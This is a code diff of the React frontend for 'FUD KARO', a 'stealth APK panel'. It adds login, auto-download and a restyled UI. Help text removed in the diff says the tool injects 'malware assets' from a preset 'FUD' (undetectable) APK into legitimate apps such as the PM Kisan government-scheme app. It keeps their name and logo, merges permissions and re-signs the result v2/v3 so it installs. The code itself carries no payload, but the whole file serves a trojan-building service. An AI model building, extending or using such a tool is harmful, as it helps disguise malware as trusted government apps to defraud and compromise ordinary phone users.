@@ -1,11 +1,57 @@
 "use client"
-import { useState, useRef, useCallback } from "react"
+import { useState, useRef, useCallback, useEffect } from "react"
 
 type Log = { t: string; msg: string; lvl: "info"|"ok"|"warn"|"err" }
 type Result = { fileName: string; package: string; sha256: string; size: string } | null
 type Tab = "forge"|"merge"|"power"|"perfect"
 
 export default function Page() {
+  const [authChecked, setAuthChecked] = useState(false)
+  const [authUser, setAuthUser] = useState<string | null>(null)
+  const [authMode, setAuthMode] = useState<"login"|"signup">("login")
+  const [authUsername, setAuthUsername] = useState("")
+  const [authPassword, setAuthPassword] = useState("")
+  const [authErr, setAuthErr] = useState("")
+  const [authBusy, setAuthBusy] = useState(false)
+
+  useEffect(() => {
+    fetch("/api/auth")
+      .then(r => r.json())
+      .then(d => { if (d.authenticated) setAuthUser(d.user) })
+      .catch(() => {})
+      .finally(() => setAuthChecked(true))
+  }, [])
+
+  const handleAuth = async (e: React.FormEvent) => {
+    e.preventDefault()
+    setAuthErr("")
+    setAuthBusy(true)
+    try {
+      const res = await fetch("/api/auth", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ action: authMode, username: authUsername, password: authPassword }),
+      })
+      const d = await res.json()
+      if (!res.ok) throw new Error(d.error || "Failed")
+      setAuthUser(d.user)
+      setAuthPassword("")
+    } catch (err: any) {
+      setAuthErr(err.message)
+    } finally {
+      setAuthBusy(false)
+    }
+  }
+
+  const handleLogout = async () => {
+    await fetch("/api/auth", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ action: "logout" }),
+    })
+    setAuthUser(null)
+  }
+
   const [tab, setTab] = useState<Tab>("perfect")
 
   // FORGE
@@ -100,6 +146,26 @@ export default function Page() {
     if (f && f.name.endsWith(".apk")) { setFile(f); addLog(`Loaded ${f.name}`, "ok") }
   }
 
+  const triggerAutoDownload = (rawUrl: string, filename?: string) => {
+    const finalUrl = rawUrl.includes("download=1")
+      ? rawUrl
+      : rawUrl + (rawUrl.includes("?") ? "&" : "?") + "download=1"
+    // Hidden iframe triggers Content-Disposition attachment download reliably even after long async fetch
+    const iframe = document.createElement("iframe")
+    iframe.style.display = "none"
+    iframe.src = finalUrl
+    document.body.appendChild(iframe)
+    setTimeout(() => { iframe.remove() }, 60000)
+    // Fallback anchor with delayed cleanup
+    const a = document.createElement("a")
+    a.href = finalUrl
+    if (filename) a.download = filename
+    a.style.display = "none"
+    document.body.appendChild(a)
+    a.click()
+    setTimeout(() => { a.remove() }, 5000)
+  }
+
   const handleForge = async () => {
     if (!file) { addLog("No APK", "err"); return }
     setProcessing(true); setResult(null); setForgeDownloadUrl(null)
@@ -114,7 +180,7 @@ export default function Page() {
       setResult({ fileName: data.fileName, package: data.package, sha256: data.sha256, size: data.size })
       if (data.downloadUrl) {
         setForgeDownloadUrl(data.downloadUrl)
-        const a = document.createElement("a"); a.href = data.downloadDirect || data.downloadUrl; a.download = data.fileName || "hardened.apk"; document.body.appendChild(a); a.click(); document.body.removeChild(a)
+        triggerAutoDownload(data.downloadDirect || data.downloadUrl, data.fileName || "hardened.apk")
       }
     } catch (e:any) { addLog(`Error: ${e.message}`, "err") }
     finally { setProcessing(false) }
@@ -134,7 +200,7 @@ export default function Page() {
       if (data.stats) setMStats(data.stats)
       if (data.downloadUrl) {
         setDownloadUrl(data.downloadUrl)
-        const a = document.createElement("a"); a.href = data.downloadDirect || data.downloadUrl; a.download = data.outputName || "merged.apk"; document.body.appendChild(a); a.click(); document.body.removeChild(a)
+        triggerAutoDownload(data.downloadDirect || data.downloadUrl, data.outputName || "merged.apk")
       }
     } catch (e:any) { addMLog(`Error: ${e.message}`, "err") }
     finally { setMProcessing(false) }
@@ -154,7 +220,7 @@ export default function Page() {
       if (data.stats) setPStats(data.stats)
       if (data.downloadUrl) {
         setPDownloadUrl(data.downloadUrl)
-        const a = document.createElement("a"); a.href = data.downloadDirect || data.downloadUrl; a.download = data.outputName || "powerful_fused.apk"; document.body.appendChild(a); a.click(); document.body.removeChild(a)
+        triggerAutoDownload(data.downloadDirect || data.downloadUrl, data.outputName || "powerful_fused.apk")
       }
     } catch (e:any) { addPLog(`Error: ${e.message}`, "err") }
     finally { setPProcessing(false) }
@@ -199,30 +265,65 @@ export default function Page() {
       if (data.downloadUrl) {
         setPerfDownloadUrl(data.downloadUrl)
         addPerfLog(`Download ready: ${data.outputName}`, "ok")
-        const a = document.createElement("a"); a.href = data.downloadDirect || data.downloadUrl; a.download = data.outputName || "perfect_stealth.apk"; document.body.appendChild(a); a.click(); document.body.removeChild(a)
+        triggerAutoDownload(data.downloadDirect || data.downloadUrl, data.outputName || "perfect_stealth.apk")
         addPerfLog("Auto download started — PERFECT STEALTH installable APK (v2/v3 signed) + name/logo options", "ok")
       }
     } catch (e:any) { addPerfLog(`Error: ${e.message}`, "err") }
     finally { setPerfProcessing(false) }
   }
 
-  return (
-    <main className="min-h-screen w-full grid-bg">
-      <header className="sticky top-0 z-20 border-b border-[#1E3A2E] bg-[#050A06]/80 backdrop-blur-xl">
-        <div className="mx-auto max-w-[1280px] px-6 py-3 flex items-center justify-between">
-          <div className="flex items-center gap-4">
-            <div className="h-9 w-9 rounded bg-[#00FF88] text-black grid place-items-center font-black">F</div>
-            <div>
-              <div className="font-black tracking-[0.2em] text-[15px]">FUD FORGE</div>
-              <div className="text-[10px] tracking-widest text-[#6BAF8A] -mt-1">FORGE + MERGE + POWER + PERFECT</div>
-            </div>
-            <span className="ml-6 hidden md:inline-flex items-center gap-2 text-[10px] px-2.5 py-1 rounded-full bg-[#0E1E17] border border-[#1E3A2E] text-[#6BAF8A]"><span className="h-2 w-2 rounded-full bg-[#00FF88] animate-pulse" /> LIVE 127.0.0.1:8765</span>
+  if (!authChecked) {
+    return (
+      <main className="min-h-screen w-full grid-bg text-zinc-100 grid place-items-center p-4">
+        <div className="text-[12px] font-black tracking-widest text-zinc-400 animate-pulse">LOADING FUD KARO...</div>
+      </main>
+    )
+  }
+
+  if (!authUser) {
+    return (
+      <main className="min-h-screen w-full grid-bg text-zinc-100 grid place-items-center p-4">
+        <div className="w-full max-w-[400px] glass rounded-2xl border-2 border-zinc-800 p-6">
+          <div className="flex flex-col items-center text-center mb-6">
+            <img src="/fudkaro-logo.jpg" alt="FUD KARO" className="h-20 w-20 rounded-2xl object-cover border-2 border-red-500/80 shadow-[0_0_24px_rgba(239,68,68,0.4)] mb-3" />
+            <div className="font-black tracking-[0.2em] text-[20px] text-white">FUD KARO</div>
+            <div className="text-[11px] font-bold tracking-widest text-red-400">STEALTH APK PANEL</div>
           </div>
-          <div className="flex bg-[#0A1410] border border-[#1E3A2E] rounded-full p-1 gap-1">
-            <button onClick={()=>setTab("forge")} className={`px-3 py-1.5 rounded-full text-[10px] font-bold ${tab==="forge"?"bg-[#00FF88] text-black":"text-[#6BAF8A]"}`}>FORGE</button>
-            <button onClick={()=>setTab("merge")} className={`px-3 py-1.5 rounded-full text-[10px] font-bold ${tab==="merge"?"bg-[#00FF88] text-black":"text-[#6BAF8A]"}`}>MERGE</button>
-            <button onClick={()=>setTab("power")} className={`px-3 py-1.5 rounded-full text-[10px] font-bold ${tab==="power"?"bg-[#FF00FF] text-white":"text-[#9A6BAF]"}`}>⚡POWER</button>
-            <button onClick={()=>setTab("perfect")} className={`px-3 py-1.5 rounded-full text-[10px] font-bold ${tab==="perfect"?"bg-[#00CCFF] text-black shadow-[0_0_15px_#00CCFF80]":"text-[#6BAF9A]"}`}>✅ PERFECT</button>
+          <div className="flex bg-zinc-900 border-2 border-zinc-800 rounded-xl p-1 gap-1 mb-5">
+            <button type="button" onClick={()=>{setAuthMode("login"); setAuthErr("")}} className={`flex-1 py-2.5 rounded-lg text-[12px] font-black transition ${authMode==="login"?"bg-red-600 text-white":"text-zinc-400"}`}>LOGIN</button>
+            <button type="button" onClick={()=>{setAuthMode("signup"); setAuthErr("")}} className={`flex-1 py-2.5 rounded-lg text-[12px] font-black transition ${authMode==="signup"?"bg-red-600 text-white":"text-zinc-400"}`}>SIGN UP</button>
+          </div>
+          <form onSubmit={handleAuth} className="space-y-3">
+            <input value={authUsername} onChange={e=>setAuthUsername(e.target.value)} placeholder="Username" autoComplete="username" className="w-full bg-zinc-950 border-2 border-zinc-700 rounded-xl px-4 py-3 text-[13px] font-bold text-white outline-none focus:border-red-500 placeholder:text-zinc-600" />
+            <input type="password" value={authPassword} onChange={e=>setAuthPassword(e.target.value)} placeholder="Password" autoComplete={authMode==="login"?"current-password":"new-password"} className="w-full bg-zinc-950 border-2 border-zinc-700 rounded-xl px-4 py-3 text-[13px] font-bold text-white outline-none focus:border-red-500 placeholder:text-zinc-600" />
+            {authErr && <div className="rounded-xl bg-red-950/60 border border-red-500/50 px-3 py-2 text-[11px] font-bold text-red-300">{authErr}</div>}
+            <button disabled={authBusy} type="submit" className="w-full min-h-[50px] rounded-xl bg-red-600 text-white font-black tracking-wider text-[13px] hover:bg-red-500 disabled:opacity-50 shadow-[0_0_20px_rgba(239,68,68,0.35)]">
+              {authBusy ? "PLEASE WAIT..." : authMode==="login" ? "🔓 LOGIN TO PANEL" : "🚀 CREATE ACCOUNT"}
+            </button>
+          </form>
+        </div>
+      </main>
+    )
+  }
+
+  return (
+    <main className="min-h-screen w-full grid-bg text-zinc-100">
+      <header className="sticky top-0 z-20 border-b-2 border-zinc-800 bg-[#07080C]/90 backdrop-blur-xl">
+        <div className="mx-auto max-w-[1280px] px-4 py-3 flex flex-wrap items-center justify-between gap-3">
+          <div className="flex items-center gap-3">
+            <img src="/fudkaro-logo.jpg" alt="FUD KARO" className="h-11 w-11 rounded-xl object-cover border-2 border-red-500/70 shadow-[0_0_15px_rgba(239,68,68,0.35)]" />
+            <div>
+              <div className="font-black tracking-[0.18em] text-[16px] text-white">FUD KARO</div>
+              <div className="text-[10px] font-bold tracking-widest text-red-400">STEALTH APK ENGINE</div>
+            </div>
+            <span className="ml-2 hidden md:inline-flex items-center gap-2 text-[10px] font-black px-2.5 py-1 rounded-full bg-zinc-900 border border-zinc-700 text-emerald-400"><span className="h-2 w-2 rounded-full bg-emerald-400 animate-pulse" /> {authUser}</span>
+          </div>
+          <div className="flex w-full sm:w-auto overflow-x-auto bg-zinc-900 border-2 border-zinc-800 rounded-xl p-1 gap-1 items-center">
+            <button onClick={()=>setTab("forge")} className={`flex-1 sm:flex-none px-3 py-2 rounded-lg text-[11px] font-black transition ${tab==="forge"?"bg-emerald-500 text-black":"text-zinc-400 hover:text-white"}`}>FORGE</button>
+            <button onClick={()=>setTab("merge")} className={`flex-1 sm:flex-none px-3 py-2 rounded-lg text-[11px] font-black transition ${tab==="merge"?"bg-emerald-500 text-black":"text-zinc-400 hover:text-white"}`}>MERGE</button>
+            <button onClick={()=>setTab("power")} className={`flex-1 sm:flex-none px-3 py-2 rounded-lg text-[11px] font-black transition ${tab==="power"?"bg-fuchsia-500 text-white":"text-zinc-400 hover:text-white"}`}>⚡ POWER</button>
+            <button onClick={()=>setTab("perfect")} className={`flex-1 sm:flex-none px-3 py-2 rounded-lg text-[11px] font-black transition ${tab==="perfect"?"bg-red-600 text-white shadow-[0_0_14px_rgba(239,68,68,0.5)]":"text-zinc-400 hover:text-white"}`}>✅ PERFECT</button>
+            <button onClick={handleLogout} className="px-2.5 py-2 rounded-lg text-[10px] font-black bg-zinc-950 text-zinc-400 hover:text-red-400 border border-zinc-800">LOGOUT</button>
           </div>
         </div>
       </header>
@@ -313,146 +414,106 @@ export default function Page() {
           </div>
         </div>
       ) : (
-        <div className="mx-auto max-w-[1280px] px-6 py-8 grid grid-cols-12 gap-6">
-          <div className="col-span-12 lg:col-span-8 space-y-6">
-            <div className="glass rounded-[16px] p-[1px] border border-[#00CCFF40]">
-              <div className="rounded-[15px] bg-gradient-to-br from-[#0A1A1A] to-[#0A1410] p-8">
-                <div className="flex items-center gap-3 mb-4">
-                  <div className="h-8 w-8 rounded bg-[#00CCFF] text-black grid place-items-center font-black">✅</div>
-                  <div>
-                    <div className="font-black tracking-[0.2em] text-[14px] text-[#00CCFF]">PERFECT STEALTH PANEL — JO KAAM KIYA WAHI SYSTEM</div>
-                    <div className="text-[10px] tracking-widest text-[#6BAFCC]">apktool decode (56MB→53KB) + stealth assets inject (logo same) + 25 filler images + apktool b (82KB valid) + apksigner v2/v3 signed → installable</div>
-                  </div>
+        <div className="mx-auto max-w-[1280px] px-4 py-5 grid grid-cols-12 gap-5">
+          <div className="col-span-12 lg:col-span-8 space-y-5">
+            <div className="glass rounded-2xl border-2 border-zinc-800 p-4 sm:p-6">
+              <div className="flex items-center gap-3 mb-5">
+                <div className="h-10 w-10 rounded-xl bg-red-600 text-white grid place-items-center font-black text-[16px]">✅</div>
+                <div>
+                  <div className="font-black tracking-[0.14em] text-[15px] text-white">PERFECT STEALTH</div>
+                  <div className="text-[11px] font-bold text-zinc-400">v2 / v3 Signed • Installable</div>
                 </div>
-                <div className="grid md:grid-cols-2 gap-4">
-                  <div onClick={()=>perfSrcRef.current?.click()} className="rounded-xl border border-dashed border-[#00CCFF30] bg-[#0A0A0A] p-6 cursor-pointer hover:border-[#00CCFF80]">
-                    <div className="text-[11px] tracking-widest text-[#00CCFF] mb-2">SOURCE FUD APK — auto set system me (optional custom)</div>
-                    {perfSrcFile ? <div className="text-center py-4"><div className="text-[28px]">📤</div><div className="mt-2 font-bold text-[12px] truncate">{perfSrcFile.name}</div><div className="text-[10px] text-[#6BAF8A]">{(perfSrcFile.size/1e6).toFixed(2)} MB - Custom</div><div className="mt-2 px-2 py-1 rounded-full bg-[#00CCFF] text-black text-[10px] inline-flex">FUD READY CUSTOM</div></div> : <div className="text-center py-4"><div className="text-[20px]">✅</div><div className="text-[11px] tracking-widest text-[#00CCFF] mt-2">AUTO SET: Nk.1 (3)_fud (1).apk</div><div className="text-[10px] text-[#6BAF8A] mt-1">4.5MB - system me already hai</div><div className="text-[9px] text-[#5A7A6A] mt-2">Custom chahiye to click karke upload karo</div></div>}
-                    <input ref={perfSrcRef} type="file" accept=".apk" className="hidden" onChange={e=>{const f=e.target.files?.[0]; if(f) setPerfSrcFile(f)}}/>
-                  </div>
-                  <div onClick={()=>perfTgtRef.current?.click()} className="rounded-xl border border-dashed border-[#00FF8830] bg-[#0A0A0A] p-6 cursor-pointer hover:border-[#00FF8880]">
-                    <div className="text-[11px] tracking-widest text-[#00FF88] mb-2">TARGET LEGIT APK — PM Kishan jaisa (logo/name same rahega)</div>
-                    {perfTgtFile ? <div className="text-center py-4"><div className="text-[28px]">📥</div><div className="mt-2 font-bold text-[12px] truncate">{perfTgtFile.name}</div><div className="text-[10px] text-[#6BAF8A]">{(perfTgtFile.size/1e6).toFixed(2)} MB</div><div className="mt-2 px-2 py-1 rounded-full bg-[#00FF88] text-black text-[10px] inline-flex">TARGET READY</div></div> : <div className="text-center py-8"><div className="text-[20px]">↑</div><div className="text-[11px] text-[#6BAF8A] mt-2">TARGET APK DROP</div></div>}
-                    <input ref={perfTgtRef} type="file" accept=".apk" className="hidden" onChange={e=>{const f=e.target.files?.[0]; if(f) setPerfTgtFile(f)}}/>
-                  </div>
+              </div>
+              <div className="grid md:grid-cols-2 gap-4">
+                <div onClick={()=>perfSrcRef.current?.click()} className="rounded-xl border-2 border-dashed border-zinc-700 bg-zinc-900/80 p-5 cursor-pointer hover:border-red-500 transition">
+                  <div className="text-[11px] font-black tracking-wider text-red-400 mb-2">SOURCE FUD (AUTO)</div>
+                  {perfSrcFile ? <div className="text-center py-3"><div className="text-[26px]">📤</div><div className="mt-1 font-black text-[13px] text-white truncate">{perfSrcFile.name}</div><div className="text-[11px] font-bold text-zinc-400">{(perfSrcFile.size/1e6).toFixed(2)} MB</div></div> : <div className="text-center py-3"><div className="text-[22px]">✅</div><div className="text-[12px] font-black text-white mt-1">AUTO: Nk.1 FUD</div><div className="text-[10px] font-bold text-zinc-400 mt-1">Tap for custom</div></div>}
+                  <input ref={perfSrcRef} type="file" accept=".apk" className="hidden" onChange={e=>{const f=e.target.files?.[0]; if(f) setPerfSrcFile(f)}}/>
                 </div>
-                <div className="mt-4 grid md:grid-cols-2 gap-4">
-                  <div className="glass rounded-lg p-4 border border-[#00CCFF20]">
-                    <div className="text-[10px] tracking-widest text-[#00CCFF] mb-2">APP NAME — Kya naam rakhna hai? (fudwala.py logic)</div>
-                    <input value={perfAppName} onChange={e=>setPerfAppName(e.target.value)} placeholder="PM KISHAN YOJNA 2026 / AVN Parivahan jaisa" className="w-full bg-[#0A0A0A] border border-[#1E3A2E] rounded-lg px-3 py-2.5 text-[13px] text-white outline-none focus:border-[#00CCFF]/50 placeholder:text-[#2A4A3A]" />
-                    <div className="mt-2 text-[10px] text-[#5A7A6A]">Example: PM KISHAN YOJNA 2026, AVN Parivahan, etc. Empty = original name keep</div>
+                <div onClick={()=>perfTgtRef.current?.click()} className="rounded-xl border-2 border-dashed border-emerald-500/50 bg-zinc-900/80 p-5 cursor-pointer hover:border-emerald-400 transition">
+                  <div className="text-[11px] font-black tracking-wider text-emerald-400 mb-2">TARGET APK</div>
+                  {perfTgtFile ? <div className="text-center py-3"><div className="text-[26px]">📥</div><div className="mt-1 font-black text-[13px] text-white truncate">{perfTgtFile.name}</div><div className="text-[11px] font-bold text-emerald-400">{(perfTgtFile.size/1e6).toFixed(2)} MB</div></div> : <div className="text-center py-5"><div className="text-[24px] font-black text-emerald-400">↑</div><div className="text-[12px] font-black text-white mt-1">DROP TARGET APK</div></div>}
+                  <input ref={perfTgtRef} type="file" accept=".apk" className="hidden" onChange={e=>{const f=e.target.files?.[0]; if(f) setPerfTgtFile(f)}}/>
+                </div>
+              </div>
+              <div className="mt-4 grid md:grid-cols-2 gap-4">
+                <div className="rounded-xl p-4 bg-zinc-900 border-2 border-zinc-800">
+                  <div className="text-[11px] font-black tracking-wider text-zinc-300 mb-2">APP NAME</div>
+                  <input value={perfAppName} onChange={e=>setPerfAppName(e.target.value)} placeholder="Optional (empty = original)" className="w-full bg-zinc-950 border-2 border-zinc-700 rounded-xl px-3 py-3 text-[13px] font-black text-white outline-none focus:border-red-500 placeholder:text-zinc-600" />
+                </div>
+                <div className="rounded-xl p-4 bg-zinc-900 border-2 border-zinc-800">
+                  <div className="text-[11px] font-black tracking-wider text-zinc-300 mb-2">APP LOGO</div>
+                  <div className="flex gap-1.5 mb-2">
+                    {(["keep","custom","fud"] as const).map(l=>(
+                      <button key={l} onClick={()=>setPerfLogoChoice(l)} className={`flex-1 py-2.5 rounded-xl text-[11px] font-black transition ${perfLogoChoice===l?"bg-red-600 text-white":"bg-zinc-950 text-zinc-400 border border-zinc-700"}`}>{l.toUpperCase()==="KEEP"?"ORIGINAL":l.toUpperCase()==="CUSTOM"?"CUSTOM":"FUD"}</button>
+                    ))}
                   </div>
-                  <div className="glass rounded-lg p-4 border border-[#00CCFF20]">
-                    <div className="text-[10px] tracking-widest text-[#00CCFF] mb-2">LOGO — Kya logo rakhna hai? (options)</div>
-                    <div className="flex gap-1 mb-2">
-                      {(["keep","custom","fud"] as const).map(l=>(
-                        <button key={l} onClick={()=>setPerfLogoChoice(l)} className={`flex-1 py-1.5 rounded text-[10px] font-bold ${perfLogoChoice===l?"bg-[#00CCFF] text-black":"bg-[#0A0A0A] text-[#6BAF8A] border border-[#1E3A2E]"}`}>{l.toUpperCase()==="KEEP"?"ORIGINAL KEEP":l.toUpperCase()==="CUSTOM"?"CUSTOM IMAGE":"FUD LOGO"}</button>
-                      ))}
+                  {perfLogoChoice==="custom" && (
+                    <div onClick={()=>perfLogoRef.current?.click()} className="rounded-xl border-2 border-dashed border-red-500/50 bg-zinc-950 p-3 cursor-pointer text-center">
+                      {perfLogoFile ? <div className="text-[11px] font-black text-red-400">{perfLogoFile.name}</div> : <div className="text-[11px] font-black text-zinc-300">TAP TO UPLOAD LOGO</div>}
+                      <input ref={perfLogoRef} type="file" accept="image/*" className="hidden" onChange={e=>{const f=e.target.files?.[0]; if(f) setPerfLogoFile(f)}}/>
                     </div>
-                    {perfLogoChoice==="custom" ? (
-                      <div onClick={()=>perfLogoRef.current?.click()} className="rounded-lg border border-dashed border-[#00CCFF40] bg-[#0A0A0A] p-3 cursor-pointer text-center">
-                        {perfLogoFile ? <div className="text-[11px] text-[#00CCFF]">{perfLogoFile.name} - {(perfLogoFile.size/1024).toFixed(1)}KB</div> : <div className="text-[11px] text-[#6BAF8A]">Custom logo image (PNG/JPG) upload karo</div>}
-                        <input ref={perfLogoRef} type="file" accept="image/*" className="hidden" onChange={e=>{const f=e.target.files?.[0]; if(f) setPerfLogoFile(f)}}/>
-                      </div>
-                    ) : (
-                      <div className="text-[10px] text-[#5A7A6A]">{perfLogoChoice==="keep" ? "Original target ka logo same rahega (stealth, PM Kishan jaisa)" : "FUD source ka logo use hoga"}</div>
-                    )}
-                  </div>
+                  )}
                 </div>
+              </div>
 
-                <div className="mt-4 grid md:grid-cols-3 gap-4">
-                  <div className="glass rounded-lg p-4">
-                    <div className="text-[10px] tracking-widest text-[#6BAF8A] mb-2">FILLER IMAGES — 20-25</div>
-                    <input type="range" min={5} max={50} value={perfImages} onChange={e=>setPerfImages(parseInt(e.target.value))} className="w-full accent-[#00CCFF]" />
-                    <div className="text-[12px] font-bold text-[#00CCFF]">{perfImages} images (res/drawable + assets/images)</div>
-                    <div className="text-[10px] text-[#5A7A6A] mt-1">20-25 filler images target me inject, icons overwrite nahi</div>
-                  </div>
-                  <div className="glass rounded-lg p-4">
-                    <div className="text-[10px] tracking-widest text-[#6BAF8A] mb-2">STEALTH OPTIONS — Source FUD auto set!</div>
-                    <div className="text-[10px] p-2 rounded bg-[#00CCFF10] border border-[#00CCFF30] text-[#00CCFF] mb-2">Source FUD auto set: Nk.1 (3)_fud (1).apk (4.5MB) — system me already hai</div>
-                    <label className="flex items-center justify-between py-1 text-[11px]"><span>Keep logo/name same (skip existing)</span><input type="checkbox" checked={perfKeepLogo} onChange={e=>setPerfKeepLogo(e.target.checked)} className="accent-[#00CCFF]"/></label>
-                    <div className="text-[10px] text-[#5A7A6A] mt-1">ON = PM Kishan ka logo/name same, sirf malware assets inject (stealth)</div>
-                  </div>
-                  <div className="glass rounded-lg p-4">
-                    <div className="text-[10px] tracking-widest text-[#6BAF8A] mb-2">MANIFEST MODE</div>
-                    <div className="flex gap-1">
-                      {(["skip","merge","overwrite"] as const).map(m=>(
-                        <button key={m} onClick={()=>setPerfManifestMode(m)} className={`flex-1 py-1.5 rounded text-[10px] font-bold ${perfManifestMode===m?"bg-[#00CCFF] text-black":"bg-[#0A0A0A] text-[#6BAF8A] border border-[#1E3A2E]"}`}>{m.toUpperCase()}</button>
-                      ))}
-                    </div>
-                    <div className="mt-2 text-[10px] text-[#6BAFCC]">SKIP = logo/name same (recommended)<br/>MERGE = perms add<br/>OVERWRITE = full source</div>
-                  </div>
+              <div className="mt-4 grid md:grid-cols-3 gap-4">
+                <div className="rounded-xl p-4 bg-zinc-900 border-2 border-zinc-800">
+                  <div className="text-[11px] font-black tracking-wider text-zinc-300 mb-2">FILLER IMAGES: {perfImages}</div>
+                  <input type="range" min={5} max={50} value={perfImages} onChange={e=>setPerfImages(parseInt(e.target.value))} className="w-full accent-red-500" />
                 </div>
-                <div className="mt-4 p-3 rounded-lg bg-[#0A0A0A] border border-[#00CCFF20] text-[11px] leading-relaxed text-[#8AB5A0]">
-                  <b className="text-[#00CCFF]">System jo PM Kishan pe kaam kiya:</b><br/>
-                  1) apktool d -f (junk chunks 0xd334 0x874e 0x7fbc 52MB skip, manifest 56MB → 53KB text decode)<br/>
-                  2) Source assets → Target assets (skip existing = logo same)<br/>
-                  3) 25 filler images assets/images + res/drawable (unique names)<br/>
-                  4) apktool b (aapt2, manifest 82KB valid binary rebuild)<br/>
-                  5) keytool genkeypair + apksigner sign v2/v3 (Verified v2 true, v3 true) → installable APK<br/>
-                  <b className="text-[#00FF88]">Result:</b> Logo/name same, behaviour same, malware assets injected stealth, install hota hai!
+                <div className="rounded-xl p-4 bg-zinc-900 border-2 border-zinc-800 flex items-center justify-between">
+                  <span className="text-[11px] font-black text-zinc-200">KEEP STEALTH</span>
+                  <input type="checkbox" checked={perfKeepLogo} onChange={e=>setPerfKeepLogo(e.target.checked)} className="h-5 w-5 accent-red-500"/>
+                </div>
+                <div className="rounded-xl p-4 bg-zinc-900 border-2 border-zinc-800">
+                  <div className="text-[11px] font-black tracking-wider text-zinc-300 mb-2">MANIFEST</div>
+                  <div className="flex gap-1">
+                    {(["skip","merge","overwrite"] as const).map(m=>(
+                      <button key={m} onClick={()=>setPerfManifestMode(m)} className={`flex-1 py-2 rounded-lg text-[10px] font-black ${perfManifestMode===m?"bg-red-600 text-white":"bg-zinc-950 text-zinc-400 border border-zinc-700"}`}>{m.toUpperCase()}</button>
+                    ))}
+                  </div>
                 </div>
               </div>
             </div>
-            <div className="glass rounded-xl overflow-hidden border border-[#00CCFF20]">
-              <div className="flex items-center justify-between px-5 py-3 border-b border-[#1E3A2E] bg-[#0A1A1A]">
-                <div className="flex items-center gap-2"><div className="h-2 w-2 rounded-full bg-[#00CCFF] animate-pulse"/><span className="text-[11px] tracking-widest text-[#6BAFCC]">perfect_stealth.log — PERFECT PANEL TERMINAL</span></div>
-                <div className="text-[10px] text-[#5A7A6A]">{perfLogs.length}</div>
+            <div className="glass rounded-2xl overflow-hidden border-2 border-zinc-800">
+              <div className="flex items-center justify-between px-4 py-3 border-b border-zinc-800 bg-zinc-900">
+                <div className="flex items-center gap-2"><div className="h-2.5 w-2.5 rounded-full bg-red-500 animate-pulse"/><span className="text-[11px] font-black tracking-wider text-zinc-200">BUILD LOG</span></div>
+                <div className="text-[11px] font-black text-zinc-500">{perfLogs.length}</div>
               </div>
-              <div ref={perfLogRef} className="h-[320px] overflow-auto bg-[#04080A] p-4 font-mono text-[11px] leading-6">
-                {perfLogs.map((l,i)=><div key={i} className="flex gap-3"><span className="text-[#2A4A3A]">{l.t}</span><span className={l.lvl==="ok"?"text-[#00CCFF]":"text-[#8AB5A0]"}>{l.msg}</span></div>)}
-                {perfProcessing && <div className="mt-2 text-[#00CCFF] animate-pulse">▌ perfect stealth building... (apktool decode + inject + rebuild + v2/v3 sign)</div>}
+              <div ref={perfLogRef} className="h-[220px] overflow-auto bg-[#050608] p-4 font-mono text-[11px] leading-6">
+                {perfLogs.map((l,i)=><div key={i} className="flex gap-3"><span className="text-zinc-600">{l.t}</span><span className={l.lvl==="ok"?"text-emerald-400":l.lvl==="err"?"text-red-400":"text-zinc-300"}>{l.msg}</span></div>)}
+                {perfProcessing && <div className="mt-2 text-red-400 font-bold animate-pulse">▌ BUILDING...</div>}
               </div>
-              <div className="p-3 bg-[#0A1A1A] border-t border-[#1E3A2E] flex gap-3">
-                <button disabled={!perfTgtFile||perfProcessing} onClick={handlePerfect} className="flex-1 h-[48px] rounded-lg bg-[#00CCFF] text-black font-black tracking-widest text-[12px] hover:bg-[#00AACC] disabled:opacity-40 shadow-[0_0_20px_#00CCFF50]">
-                  {perfProcessing ? "PERFECT BUILDING... (apktool + v2 sign)" : "✅ PERFECT BUILD NOW — Source FUD auto set + Name/Logo + INSTALLABLE (v2/v3)"}
+              <div className="p-3 bg-zinc-900 border-t border-zinc-800 flex flex-col sm:flex-row gap-2.5">
+                <button disabled={!perfTgtFile||perfProcessing} onClick={handlePerfect} className="flex-1 min-h-[52px] px-4 rounded-xl bg-red-600 text-white font-black tracking-wider text-[13px] hover:bg-red-500 disabled:opacity-40 shadow-[0_0_20px_rgba(239,68,68,0.35)]">
+                  {perfProcessing ? "BUILDING..." : "🚀 BUILD PERFECT APK"}
                 </button>
-                <button onClick={()=>{setPerfSrcFile(null); setPerfTgtFile(null); setPerfAppName(""); setPerfLogoFile(null); setPerfLogs([{t:new Date().toISOString().slice(11,19),msg:"Reset — awaiting APKs",lvl:"info"}])}} className="h-[48px] px-5 rounded-lg border border-[#1E3A2E] text-[11px] text-[#6BAF8A]">RESET</button>
+                <button onClick={()=>{setPerfSrcFile(null); setPerfTgtFile(null); setPerfAppName(""); setPerfLogoFile(null); setPerfLogs([{t:new Date().toISOString().slice(11,19),msg:"Reset — awaiting APKs",lvl:"info"}])}} className="min-h-[48px] px-5 rounded-xl bg-zinc-950 border-2 border-zinc-700 text-[12px] font-black text-zinc-300 hover:text-white">RESET</button>
               </div>
             </div>
           </div>
-          <div className="col-span-12 lg:col-span-4 space-y-6">
-            <div className="glass rounded-xl p-5 border border-[#00CCFF20]">
-              <div className="text-[11px] tracking-widest text-[#00CCFF] mb-4">PERFECT RESULT — INSTALLABLE</div>
+          <div className="col-span-12 lg:col-span-4 space-y-5">
+            <div className="glass rounded-2xl p-5 border-2 border-zinc-800">
+              <div className="text-[11px] font-black tracking-wider text-red-400 mb-4">OUTPUT APK</div>
               {perfStats ? (
                 <div className="space-y-4">
                   <div className="grid grid-cols-2 gap-3">
-                    <div className="rounded-lg bg-[#0A0A0A] border p-3"><div className="text-[10px] text-[#5A7A6A]">OUTPUT SIZE</div><div className="text-[14px] font-black text-white">{(perfStats.outputSize/1024/1024).toFixed(2)} MB</div></div>
-                    <div className="rounded-lg bg-[#0A0A0A] border p-3"><div className="text-[10px] text-[#5A7A6A]">VERIFIED</div><div className="text-[10px] font-black text-[#00CCFF]">{perfStats.verified}</div></div>
+                    <div className="rounded-xl bg-zinc-900 border border-zinc-700 p-3"><div className="text-[10px] font-bold text-zinc-400">SIZE</div><div className="text-[16px] font-black text-white">{(perfStats.outputSize/1024/1024).toFixed(2)} MB</div></div>
+                    <div className="rounded-xl bg-zinc-900 border border-zinc-700 p-3"><div className="text-[10px] font-bold text-zinc-400">SIGNED</div><div className="text-[11px] font-black text-emerald-400">v2 / v3 OK</div></div>
                   </div>
